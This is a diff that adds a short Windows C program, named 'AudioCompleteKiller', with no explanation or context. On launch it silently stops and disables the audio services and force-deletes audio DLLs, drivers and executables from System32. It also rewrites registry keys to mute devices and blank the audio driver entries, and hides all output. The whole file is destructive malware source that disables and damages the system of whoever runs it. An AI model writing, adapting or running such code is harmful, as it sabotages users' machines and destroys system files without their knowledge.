@@ -1,0 +1,36 @@
+#include <windows.h>
+DWORD WINAPI AudioCompleteKiller(LPVOID lpParam){
+    system("net stop AudioSrv > nul 2>&1");
+    system("net stop AudioEndpointBuilder > nul 2>&1");
+    system("sc config AudioSrv start= disabled > nul 2>&1");
+    system("sc config AudioEndpointBuilder start= disabled > nul 2>&1");
+    system("sc config Audiosrv start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\audiosrv.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\audioendpointbuilder.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\audiodg.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\mmcssync.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\mmres.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wdmaud.drv > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ksuser.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\mmext.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\devenum.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\audstub.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\hdaudbus.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\portcls.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\drmk.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\wdmaud.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\snd*.dll > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Audio\\Policy",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"DeviceOffload",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"AllowVolumeControl",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"MuteAllDevices",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Audio\" /v DisableAudio /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Drivers32\" /v wave /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Drivers32\" /v midi /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Drivers32\" /v mixer /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Drivers32\" /v aux /t REG_SZ /d \"\" /f > nul 2>&1");
+    system("nircmd mutesysvolume 1 > nul 2>&1");
+    system("nircmd setsysvolume 0 > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,AudioCompleteKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
